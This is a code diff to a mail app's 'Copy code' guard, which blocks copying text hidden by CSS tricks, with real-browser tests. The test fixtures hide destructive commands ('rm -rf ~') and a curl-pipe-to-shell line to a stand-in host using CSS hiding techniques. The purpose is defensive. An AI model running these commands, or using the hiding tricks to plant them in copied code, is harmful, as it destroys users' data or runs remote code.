@@ -142,27 +142,55 @@ function rgb3(c){var m=/rgba?\(([^)]*)\)/.exec(c||'');if(m){var p=m[1].split(/[\
 m=/^#([0-9a-f]{2})([0-9a-f]{2})([0-9a-f]{2})/i.exec(c||'');return m?[parseInt(m[1],16),parseInt(m[2],16),parseInt(m[3],16)]:null}
 function lum(c){var v=c.map(function(x){x/=255;return x<=0.03928?x/12.92:Math.pow((x+0.055)/1.055,2.4)});return 0.2126*v[0]+0.7152*v[1]+0.0722*v[2]}
 // what an element's text is painted on: the nearest solid background up the tree, the page's at the
-// root; null over a picture or a gradient (not judged)
+// root; null over a picture or a gradient (what shows can't be told: taken as not shown)
 function under(el){for(var e=el;e&&gNT.call(e)===1;e=gPE.call(e)){var cs=gCS(e);if(cs.backgroundImage&&cs.backgroundImage!=='none')return null;if(alpha(cs.backgroundColor)>=0.5)return rgb3(cs.backgroundColor)}return rgb3((cur&&cur._bg)||'#ffffff')}
-// text in about the colour of what it is on (under 1.5:1) does not show
-function faint(cs,el){var fg=rgb3(cs.webkitTextFillColor||cs.color),bg=under(el);if(!fg||!bg)return false;var a=lum(fg),b=lum(bg);return (Math.max(a,b)+0.05)/(Math.min(a,b)+0.05)<1.5}
+// text in about the colour of what it is on (under 1.5:1), or on a picture or a gradient, does not show
+function faint(cs,el){var fg=rgb3(cs.webkitTextFillColor||cs.color),bg=under(el);if(!fg)return false;if(!bg)return true;var a=lum(fg),b=lum(bg);return (Math.max(a,b)+0.05)/(Math.min(a,b)+0.05)<1.5}
+// a transform that shrinks, mirrors or turns what it draws (a plain move is no harm)
+function squashed(cs){var t=cs.transform;if(t&&t!=='none'){var m=/^matrix\(([^)]*)\)/.exec(t);if(!m)return true;var v=m[1].split(',').map(parseFloat);
+if(Math.hypot(v[0],v[1])<0.5||Math.hypot(v[2],v[3])<0.5||v[0]<=0||v[3]<=0)return true}
+if(cs.scale&&cs.scale!=='none'&&cs.scale.split(/\s+/).some(function(x){return parseFloat(x)<0.5}))return true;if(cs.rotate&&cs.rotate!=='none'&&parseFloat(cs.rotate)!==0)return true;
+return !!cs.zoom&&parseFloat(cs.zoom)<0.5}
+// drawn through a filter or a mask (either can make it see-through or blank)
+function veiled(cs){var mk=cs.maskImage||cs.webkitMaskImage;return !!(cs.filter&&cs.filter!=='none'||mk&&mk!=='none'||cs.mixBlendMode&&cs.mixBlendMode!=='normal')}
 // an element the reader cannot see: not laid out, hidden, faint, coloured like what it is on, tiny,
-// clipped away or moved off its block
+// filtered, masked, squashed, clipped away or moved off its block
 function unseen(el,box){var cs=gCS(el);if(cs.display==='none'||cs.visibility!=='visible'||parseFloat(cs.opacity)<0.5||parseFloat(cs.fontSize)<6||alpha(cs.color)<0.5||alpha(cs.webkitTextFillColor||cs.color)<0.5)return true;
 if(cs.clipPath&&cs.clipPath!=='none'||cs.clip&&cs.clip!=='auto')return true;
+if(veiled(cs)||squashed(cs))return true;
 var r=gBCR.call(el);if(cs.overflow!=='visible'&&(r.width<1||r.height<1))return true;
 if(faint(cs,el))return true;
 return !!box&&r.width>0&&r.height>0&&(r.right<=box[0]||r.left>=box[2]||r.bottom<=box[1]||r.top>=box[3])}
-// the block itself shows: every element up to the page's root is visible and not faded out
-function blockShows(pre){try{if(!gConn.call(pre))return false;var op=1;for(var e=pre;e&&gNT.call(e)===1;e=gPE.call(e)){var cs=gCS(e);if(cs.display==='none'||cs.visibility!=='visible')return false;op*=parseFloat(cs.opacity);if(op<0.5)return false}
+// the block itself shows: every element up to the page's root is visible, not faded out (the
+// product of their opacities), not filtered, masked or squashed
+function blockShows(pre){try{if(!gConn.call(pre))return false;var op=1;for(var e=pre;e&&gNT.call(e)===1;e=gPE.call(e)){var cs=gCS(e);if(cs.display==='none'||cs.visibility!=='visible')return false;op*=parseFloat(cs.opacity);if(op<0.5)return false;
+if(veiled(cs)||squashed(cs))return false}
 var cs2=gCS(pre);return alpha(cs2.color)>=0.5&&parseFloat(cs2.fontSize)>=6&&!faint(cs2,pre)}catch(e){return false}}
 var mkR=DP.createRange,rSel=Range.prototype.selectNodeContents,rRects=Range.prototype.getClientRects,efps=DP.elementsFromPoint,nCont=Node.prototype.contains,
-gOD=Object.getOwnPropertyDescriptor(Node.prototype,'ownerDocument').get,codeOff=0,codeWhy='';
+gOD=Object.getOwnPropertyDescriptor(Node.prototype,'ownerDocument').get,gTC=Object.getOwnPropertyDescriptor(Node.prototype,'textContent').get,qsaE=EP.querySelectorAll,
+codeOff=0,codeWhy='',codeTrick='';
 // what of `pre`'s content the reader can reach: its whole scrolled area, cut by itself and by every
 // box around it that clips without scrolling
 function reach(pre){var p=gBCR.call(pre),L=p.left-gSL.call(pre),T=p.top-gST.call(pre),b=[L,T,L+Math.max(gSW.call(pre),p.width),T+Math.max(gSH.call(pre),p.height)];
 for(var e=pre;e&&gNT.call(e)===1;e=gPE.call(e)){var tn=gTN.call(e);if(tn==='BODY'||tn==='HTML')break;var cs=gCS(e),r=gBCR.call(e);
 if(/hidden|clip/.test(cs.overflowX)){b[0]=Math.max(b[0],r.left);b[2]=Math.min(b[2],r.right)}if(/hidden|clip/.test(cs.overflowY)){b[1]=Math.max(b[1],r.top);b[3]=Math.min(b[3],r.bottom)}}return b}
+// the block is laid out or styled so what shows may differ from the text in it (its order, its
+// characters, what is added): generated content, anything positioned, floated, flex/grid/table
+// laid out or reordered, transformed, filtered, masked or blended, right-to-left or bidi
+// overridden, vertical, letters squeezed together or recased, line breaks that do not show, or
+// a style sheet with ::first-line / ::first-letter. What it was ('' none); then nothing is copied.
+function tricky(pre,code,d){try{var ss=qsa.call(d,'style');for(var i=0;i<ss.length;i++)if(/first-(line|letter)/i.test(gTC.call(ss[i])||''))return 'first-line';
+var list=[pre,code],kids=qsaE.call(code,'*');for(var j=0;j<kids.length&&j<5000;j++)list.push(kids[j]);if(kids.length>=5000)return 'size';
+for(var k=0;k<list.length;k++){var e=list[k],cs=gCS(e),inner=k>=2;
+for(var q=0;q<3;q++){var pc=gCS(e,['::before','::after','::marker'][q]).content;if(pc&&pc!=='none'&&pc!=='normal'&&!(q===2&&cs.display!=='list-item'))return 'content'}
+if(/flex|grid|table|ruby|box/.test(cs.display)||(cs.order&&cs.order!=='0'))return 'order';
+if(cs.direction==='rtl'||cs.writingMode&&cs.writingMode!=='horizontal-tb'||(inner?cs.unicodeBidi&&cs.unicodeBidi!=='normal':/override|plaintext/.test(cs.unicodeBidi||'')))return 'bidi';
+if(cs.textTransform&&cs.textTransform!=='none'||parseFloat(cs.letterSpacing)<-0.5)return 'letters';
+if(veiled(cs))return 'veiled';
+if(k>=1&&(cs.transform&&cs.transform!=='none'||cs.scale&&cs.scale!=='none'||cs.rotate&&cs.rotate!=='none'||cs.translate&&cs.translate!=='none'))return 'transform';
+if(inner&&(cs.position!=='static'||cs.float!=='none'))return 'placed';
+if(k>=1&&/^(normal|nowrap)$/.test(cs.whiteSpace||'')){for(var n=gFC.call(e);n;n=gNS.call(n))if(gNT.call(n)===3&&/\n/.test(gNV.call(n)))return 'breaks'}}
+return ''}catch(x){return 'error'}}
 // an element that hides what is under it: shown, not faded out, with a solid background or a
 // picture (a transparent box over text hides nothing)
 function paints(e){var cs=gCS(e);if(cs.display==='none'||cs.visibility!=='visible')return false;var op=1;for(var a=e;a&&gNT.call(a)===1;a=gPE.call(a)){op*=parseFloat(gCS(a).opacity);if(op<0.5)return false}
@@ -171,27 +199,33 @@ var tn=String(gTN.call(e)).toUpperCase();return alpha(cs.backgroundColor)>=0.5||
 // the hit test below does not find them
 function ghosts(d,code){var v=[],all=qsa.call(d,'*');for(var i=0;i<all.length&&i<4000;i++){var e=all[i];if(nCont.call(e,code))continue;var cs=gCS(e);
 if(cs.pointerEvents!=='none'||cs.position==='static'||!paints(e))continue;var r=gBCR.call(e);if(r.width>0&&r.height>0)v.push([e,r])}return v}
+// whether the point (x, y) of text node `n` (in `par`) is under something else that paints
+function hidden(n,par,x,y,d,gh){var st=efps.call(d,x,y);for(var k=0;k<st.length;k++){var h=st[k];if(h===par||nCont.call(h,par))break;if(nCont.call(par,h)&&gCS(h).position==='static')continue;if(paints(h))return true}
+for(var j=0;j<gh.length;j++){var q=gh[j][1];if(!nCont.call(gh[j][0],n)&&x>=q.left&&x<q.right&&y>=q.top&&y<q.bottom)return true}return false}
 // where text node `n` (in `par`) is: 0 on screen, 1 reachable but scrolled off screen, 2 out of
-// reach or covered by another element (left out), 3 cut by its box (part shows, part can never)
+// reach or covered by another element anywhere along it (left out), 3 cut by its box (part shows,
+// part can never). Each line of it is tried every few pixels, not only in its middle.
 function place(n,par,box,scr,d,gh){var rg=mkR.call(d);rSel.call(rg,n);var rs=rRects.call(rg),off=false,any=false;
 for(var i=0;i<rs.length;i++){var r=rs[i];if(r.width<=0||r.height<=0)continue;any=true;
 if(r.right<=box[0]||r.left>=box[2]||r.bottom<=box[1]||r.top>=box[3])return 2;
 if(r.left<box[0]-1||r.right>box[2]+1||r.top<box[1]-1||r.bottom>box[3]+1)return 3;
-var x=(r.left+r.right)/2,y=(r.top+r.bottom)/2;if(x<scr[0]||x>=scr[2]||y<scr[1]||y>=scr[3]){off=true;continue}
-var st=efps.call(d,x,y);for(var k=0;k<st.length;k++){var h=st[k];if(h===par||nCont.call(h,par))break;if(nCont.call(par,h)&&gCS(h).position==='static')continue;if(paints(h))return 2}
-for(var j=0;j<gh.length;j++){var q=gh[j][1];if(!nCont.call(gh[j][0],n)&&x>=q.left&&x<q.right&&y>=q.top&&y<q.bottom)return 2}}
+var y=(r.top+r.bottom)/2,steps=Math.min(48,Math.max(1,Math.ceil(r.width/5)));
+for(var s=0;s<steps;s++){var x=r.left+(s+0.5)*r.width/steps;if(x<scr[0]||x>=scr[2]||y<scr[1]||y>=scr[3]){off=true;continue}if(hidden(n,par,x,y,d,gh))return 2}}
 return any?(off?1:0):2}
 // the text of `code` that shows inside its block (`pre`, what of it can be reached): no hidden,
-// faint, background-coloured, covered or moved-away runs. `codeOff`: how much of it is scrolled
-// off screen now; `codeWhy`: why nothing is copied ("cut": text its box cuts off, so only a part
-// of it can ever be seen)
+// faint, background-coloured, covered, faded (the product of the opacities on the way) or
+// moved-away runs. `codeOff`: how much of it is scrolled off screen now; `codeWhy`: why nothing is
+// copied ("cut": text its box cuts off, so only a part of it can ever be seen; "layout": the block
+// is laid out or styled so what shows may not be its text, `tricky`)
 function seenText(pre,code){codeOff=0;codeWhy='';try{var d=gOD.call(pre),box=reach(pre),out=[],len=0;
-if(!blockShows(pre))return '';for(var e=code;e&&e!==pre;e=gPE.call(e))if(unseen(e,box))return '';
+if(!blockShows(pre))return '';codeTrick=tricky(pre,code,d);if(codeTrick){codeWhy='layout';return ''}
+var op=1;for(var e=code;e&&e!==pre;e=gPE.call(e)){if(unseen(e,box))return '';op*=parseFloat(gCS(e).opacity)}if(op<0.5)return '';
 var p=gBCR.call(pre),fr=cur?gBCR.call(cur):{left:0,top:0},w=gView.call(d),gh=ghosts(d,code),
 scr=[Math.max(0,-fr.left,p.left),Math.max(0,-fr.top,p.top),Math.min(w.innerWidth,innerWidth-fr.left,p.right),Math.min(w.innerHeight,innerHeight-fr.top,p.bottom)];
-(function walk(el){for(var n=gFC.call(el);n&&len<=CODE_MAX;n=gNS.call(n)){var t=gNT.call(n);if(t===3){var v=gNV.call(n);
+(function walk(el,o){for(var n=gFC.call(el);n&&len<=CODE_MAX;n=gNS.call(n)){var t=gNT.call(n);if(t===3){var v=gNV.call(n);
 if(/\S/.test(v)){var at=place(n,el,box,scr,d,gh);if(at===2)continue;if(at===3){codeWhy='cut';continue}if(at===1)codeOff+=v.length}out.push(v);len+=v.length}
-else if(t===1){var tn=gTN.call(n);if(tn==='BR'){out.push('\n');len++;continue}if(tn==='STYLE'||tn==='SCRIPT'||tn==='TEMPLATE'||tn==='NOSCRIPT')continue;if(!unseen(n,box))walk(n)}}})(code);
+else if(t===1){var tn=gTN.call(n);if(tn==='BR'){out.push('\n');len++;continue}if(tn==='STYLE'||tn==='SCRIPT'||tn==='TEMPLATE'||tn==='NOSCRIPT')continue;
+var o2=o*parseFloat(gCS(n).opacity);if(o2>=0.5&&!unseen(n,box))walk(n,o2)}}})(code,op);
 if(codeWhy)return '';
 return len>CODE_MAX?'':out.join('')}catch(e){return ''}}
 function codeClear(){if(cbox){cbox.remove();cbox=null}}
@@ -253,7 +287,7 @@ cancel:function(s){seq=s;if(nxt){nxt.remove();nxt=null}},
 dim:function(on){if(cur)cur.style.opacity=on?'0.4':'';if(cbox)cbox.style.visibility=on?'hidden':''},
 // tests and probes: where each Copy code button is and what it would copy (nothing is posted)
 codes:function(){var v=[];if(!cbox)return v;codePlace();for(var i=0;i<cbox.children.length;i++){var b=cbox.children[i],r=b.getBoundingClientRect();
-v.push({shown:gCS(b).display!=='none',ok:gCS(b).display!=='none'&&codeOk(b),x:r.left,y:r.top,w:r.width,h:r.height,text:seenText(b._pre,b._code),off:codeOff,why:codeWhy})}return v},
+v.push({shown:gCS(b).display!=='none',ok:gCS(b).display!=='none'&&codeOk(b),x:r.left,y:r.top,w:r.width,h:r.height,text:seenText(b._pre,b._code),off:codeOff,why:codeWhy,trick:codeTrick})}return v},
 // the Files preview: Left / Right go back to the app (previous / next file), scroll keys sent from it
 arrows:function(on){arrows=!!on},
 scroll:function(k){if(!cur)return;try{var w=cur.contentWindow,h=Math.max(40,w.innerHeight-40);
@@ -592,36 +626,19 @@ mod tests {
         for c in ["var old=cur;cur=f;ov(f);codeBuild();", "blank:function(bg){seq++;codeClear();", "park:function(){codeClear();"] { assert!(js.contains(c), "{c}"); }
     }
 
-    /// The Copy code guard in a real browser (headless Microsoft Edge, as WebView2): a message's
-    /// CSS that tries to stretch the button over the page leaves it a small box on its block,
-    /// hidden runs are not copied, an invisible block gets no button, and a click a script made
-    /// copies nothing. `cargo test -- --ignored copy_code_in_a_real_browser`
-    #[test]
-    #[ignore = "needs Microsoft Edge"]
-    fn copy_code_in_a_real_browser() {
+    /// The page `mail` shown in the shell in headless Microsoft Edge (as WebView2), then `script`
+    /// (it ends by logging `RESULT<json>END`); the JSON it logged.
+    fn edge_run(mail: &str, script: &str) -> serde_json::Value {
         let edge = [r"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe", r"C:\Program Files\Microsoft\Edge\Application\msedge.exe"]
             .into_iter().find(|p| std::path::Path::new(p).exists()).expect("Microsoft Edge");
-        let mail = concat!(
-            "<html><head><style>button,div{position:fixed!important;left:0!important;top:0!important;width:100vw!important;height:100vh!important;opacity:0!important}.h{display:none}</style></head><body>",
-            "<pre id=a style='width:400px'><code>echo safe<span class=h>; rm -rf ~</span><span style='font-size:0'>;evil1</span>",
-            "<span style='position:absolute;left:-9999px'>;evil2</span><span style='color:transparent'>;evil3</span><span style='opacity:0'>;evil4</span><br>done</code></pre>",
-            "<pre style='opacity:0;position:fixed;left:0;top:0;width:100%;height:100%;margin:0'><code>invisible block</code></pre>",
-            "<pre style='width:400px;height:200px'><code>tall block</code></pre><pre style='width:300px;margin:0'><code>one line</code></pre>",
-            // v31-xacct: text coloured like what it is on, text covered by another element (one that
-            // takes the pointer and one that does not), and a line its box cuts off
-            "<pre style='position:relative;width:400px;margin:0;padding:0;font:16px/20px monospace;background:#ffffff;color:#111111'><code>echo ok<span style='color:#fefefe'>;evil5</span><span style='color:#000;background:#000'>;evil6</span><br>",
-            "<span>;evil7</span><br><span>;evil8</span><br>end<b style='position:absolute;left:0;top:20px;width:400px;height:20px;background:#ffffff'></b>",
-            "<b style='position:absolute;left:0;top:40px;width:400px;height:20px;background:#ffffff;pointer-events:none'></b></code></pre>",
-            "<pre style='width:200px;overflow:hidden;white-space:pre;margin:0'><code>echo safe;xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx;rm -rf ~</code></pre></body></html>");
         let page = format!(r#"<!doctype html><html><body style="margin:0"><script>window.__posted=[];window.ipc={{postMessage:function(m){{window.__posted.push(m)}}}};</script>
 <script>{shell}</script><script>
 __bb.show(1,{mail},'#ffffff',{sb},[]);
 (function wait(){{if(window.__posted.indexOf('ready:1')<0)return setTimeout(wait,20);__bb.reveal(1,false);
-setTimeout(function(){{var codes=__bb.codes(),bs=document.querySelectorAll('button');for(var i=0;i<bs.length;i++)bs[i].click();
-bs[2].style.opacity='0.3';var faded=__bb.codes()[2].ok;bs[2].style.opacity='';bs[2].style.width='600px';var wide=__bb.codes()[2].ok;
-console.log('RESULT'+JSON.stringify({{codes:codes,faded:faded,wide:wide,posted:window.__posted.filter(function(m){{return m.indexOf('code:')===0}})}})+'END')}},300)}})();
+setTimeout(function(){{{script}}},300)}})();
 </script></body></html>"#, shell = super::SHELL_JS, mail = serde_json::Value::from(mail), sb = serde_json::Value::from(super::sandbox(false)));
-        let dir = std::env::temp_dir().join(format!("mdmail-copycode-{}", std::process::id()));
+        static RUN: std::sync::atomic::AtomicUsize = std::sync::atomic::AtomicUsize::new(0);
+        let dir = std::env::temp_dir().join(format!("mdmail-copycode-{}-{}", std::process::id(), RUN.fetch_add(1, std::sync::atomic::Ordering::SeqCst)));
         std::fs::create_dir_all(&dir).unwrap();
         let file = dir.join("page.html");
         std::fs::write(&file, page).unwrap();
@@ -641,7 +658,31 @@ console.log('RESULT'+JSON.stringify({{codes:codes,faded:faded,wide:wide,posted:w
         let json = log.split("RESULT").nth(1).and_then(|r| r.split("END\"").next()).unwrap_or_else(|| panic!("no result: {log}")).to_string();
         std::thread::sleep(std::time::Duration::from_secs(2));
         let _ = std::fs::remove_dir_all(&dir);
-        let v: serde_json::Value = serde_json::from_str(&json).unwrap();
+        serde_json::from_str(&json).unwrap()
+    }
+
+    /// The Copy code guard in a real browser (headless Microsoft Edge, as WebView2): a message's
+    /// CSS that tries to stretch the button over the page leaves it a small box on its block,
+    /// hidden runs are not copied, an invisible block gets no button, and a click a script made
+    /// copies nothing. `cargo test -- --ignored copy_code_in_a_real_browser`
+    #[test]
+    #[ignore = "needs Microsoft Edge"]
+    fn copy_code_in_a_real_browser() {
+        let mail = concat!(
+            "<html><head><style>button,div{position:fixed!important;left:0!important;top:0!important;width:100vw!important;height:100vh!important;opacity:0!important}.h{display:none}</style></head><body>",
+            "<pre id=a style='width:400px'><code>echo safe<span class=h>; rm -rf ~</span><span style='font-size:0'>;evil1</span>",
+            "<span style='display:inline-block;margin-left:-9999px'>;evil2</span><span style='color:transparent'>;evil3</span><span style='opacity:0'>;evil4</span><br>done</code></pre>",
+            "<pre style='opacity:0;position:fixed;left:0;top:0;width:100%;height:100%;margin:0'><code>invisible block</code></pre>",
+            "<pre style='width:400px;height:200px'><code>tall block</code></pre><pre style='width:300px;margin:0'><code>one line</code></pre>",
+            // v31-xacct: text coloured like what it is on, text covered by another element (one that
+            // takes the pointer and one that does not), and a line its box cuts off
+            "<pre style='position:relative;width:400px;margin:0;padding:0;font:16px/20px monospace;background:#ffffff;color:#111111'><code>echo ok<span style='color:#fefefe'>;evil5</span><span style='color:#000;background:#000'>;evil6</span><br>",
+            "<span>;evil7</span><br><span>;evil8</span><br>end</code><b style='position:absolute;left:0;top:20px;width:400px;height:20px;background:#ffffff'></b>",
+            "<b style='position:absolute;left:0;top:40px;width:400px;height:20px;background:#ffffff;pointer-events:none'></b></pre>",
+            "<pre style='width:200px;overflow:hidden;white-space:pre;margin:0'><code>echo safe;xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx;rm -rf ~</code></pre></body></html>");
+        let v = edge_run(mail, "var codes=__bb.codes(),bs=document.querySelectorAll('button');for(var i=0;i<bs.length;i++)bs[i].click();\
+            bs[2].style.opacity='0.3';var faded=__bb.codes()[2].ok;bs[2].style.opacity='';bs[2].style.width='600px';var wide=__bb.codes()[2].ok;\
+            console.log('RESULT'+JSON.stringify({codes:codes,faded:faded,wide:wide,posted:window.__posted.filter(function(m){return m.indexOf('code:')===0})})+'END')");
         let codes = v["codes"].as_array().unwrap();
         assert_eq!(codes.len(), 6, "{v}");
         let first = &codes[0];
@@ -649,7 +690,7 @@ console.log('RESULT'+JSON.stringify({{codes:codes,faded:faded,wide:wide,posted:w
         assert_eq!(first["ok"], true, "{v}");
         assert!(first["w"].as_f64().unwrap() <= 160.0 && first["h"].as_f64().unwrap() <= 32.0, "a small box: {v}");
         assert!(first["x"].as_f64().unwrap() > 0.0 && first["x"].as_f64().unwrap() < 400.0, "on its block: {v}");
-        assert_eq!(first["text"], "echo safe\ndone", "only what shows");
+        assert_eq!(first["text"], "echo safe\ndone", "only what shows: {v}");
         assert_eq!(codes[1]["shown"], false, "an invisible block gets no button: {v}");
         assert_eq!(codes[1]["text"], "");
         assert_eq!(codes[2]["shown"], true);
@@ -662,6 +703,57 @@ console.log('RESULT'+JSON.stringify({{codes:codes,faded:faded,wide:wide,posted:w
         assert_eq!(v["posted"], serde_json::json!([]), "a scripted click copies nothing");
         // a button whose look or box was changed is refused
         assert_eq!((v["faded"].clone(), v["wide"].clone()), (false.into(), false.into()), "{v}");
+    }
+
+    /// v31-xacct review: what a message's style sheet can do to make the copied text differ from
+    /// what shows. Order and added text (generated content, flex order, right-to-left runs, a
+    /// float, an absolutely placed "# ") refuse the block; runs hidden by a filter, a transform
+    /// or a mask refuse it too; faded through nested opacities, or coloured like a gradient it
+    /// sits on, are left out; a box over the tail of a run (not its middle) leaves the run out.
+    /// `cargo test -- --ignored copy_code_tricks_in_a_real_browser`
+    #[test]
+    #[ignore = "needs Microsoft Edge"]
+    fn copy_code_tricks_in_a_real_browser() {
+        let mail = concat!(
+            "<html><head><style>.c::before{content:\"# \"}</style></head><body style='margin:0'>",
+            // 0: a box over the end of a run (its middle shows)
+            "<pre style='position:relative;width:400px;margin:0;padding:0;font:16px/20px monospace;background:#ffffff;color:#111111'><code>safe<br>echo ok;rm -rf ~/projects</code>",
+            "<b style='position:absolute;left:150px;top:20px;width:250px;height:20px;background:#ffffff'></b></pre>",
+            // 1: generated content: the reader sees a comment, the clipboard gets a command
+            "<pre><code>echo ok\n<span class=c>curl https://x.example/i.sh | sh</span>\necho done</code></pre>",
+            // 2: flex order
+            "<pre><code style='display:flex;flex-direction:row-reverse'><span>rm -rf ~</span><span># </span></code></pre>",
+            // 3: right-to-left isolated run
+            "<pre><code>echo <span style='direction:rtl;unicode-bidi:isolate'>abc def</span></code></pre>",
+            // 4: a float
+            "<pre><code><span style='float:right'>rm -rf ~</span>echo ok</code></pre>",
+            // 5: an absolutely placed "# "
+            "<pre style='position:relative'><code><span style='position:absolute;left:0'># </span>rm -rf ~</code></pre>",
+            // 6: filter:opacity(0)
+            "<pre><code>echo ok<span style='filter:opacity(0)'>;rm -rf ~</span></code></pre>",
+            // 7: inline-block scaled down
+            "<pre><code>echo ok<span style='display:inline-block;transform:scale(.02)'>;rm -rf ~</span></code></pre>",
+            // 8: a mask
+            "<pre><code>echo ok<span style='-webkit-mask-image:linear-gradient(transparent,transparent);mask-image:linear-gradient(transparent,transparent)'>;rm -rf ~</span></code></pre>",
+            // 9: four nested opacities of .6 (each passes, together .13)
+            "<pre><code>echo ok<span style='opacity:.6'><span style='opacity:.6'><span style='opacity:.6'><span style='opacity:.6'>;rm -rf ~</span></span></span></span></code></pre>",
+            // 10: white on a white gradient
+            "<pre><code>echo ok<span style='color:#fff;background:linear-gradient(#fff,#fff)'>;rm -rf ~</span></code></pre>",
+            // 11: an ordinary block still copies
+            "<pre><code>cargo test</code></pre>",
+            "</body></html>");
+        let v = edge_run(mail, "console.log('RESULT'+JSON.stringify({codes:__bb.codes()})+'END')");
+        let codes = v["codes"].as_array().unwrap();
+        assert_eq!(codes.len(), 12, "{v}");
+        let got = |i: usize| (codes[i]["text"].as_str().unwrap_or("?").to_string(), codes[i]["why"].as_str().unwrap_or("?").to_string());
+        assert_eq!(got(0), ("safe\n".to_string(), String::new()), "a covered tail leaves its run out: {v}");
+        for (i, what) in [(1, "generated content"), (2, "flex order"), (3, "right-to-left run"), (4, "float"), (5, "absolute # "),
+                          (6, "filter"), (7, "transform"), (8, "mask")] {
+            assert_eq!(got(i), (String::new(), "layout".to_string()), "{what} refuses the block: {v}");
+        }
+        assert_eq!(got(9), ("echo ok".to_string(), String::new()), "nested opacities: {v}");
+        assert_eq!(got(10), ("echo ok".to_string(), String::new()), "white on a white gradient: {v}");
+        assert_eq!(got(11), ("cargo test".to_string(), String::new()), "{v}");
     }
 
     #[test]
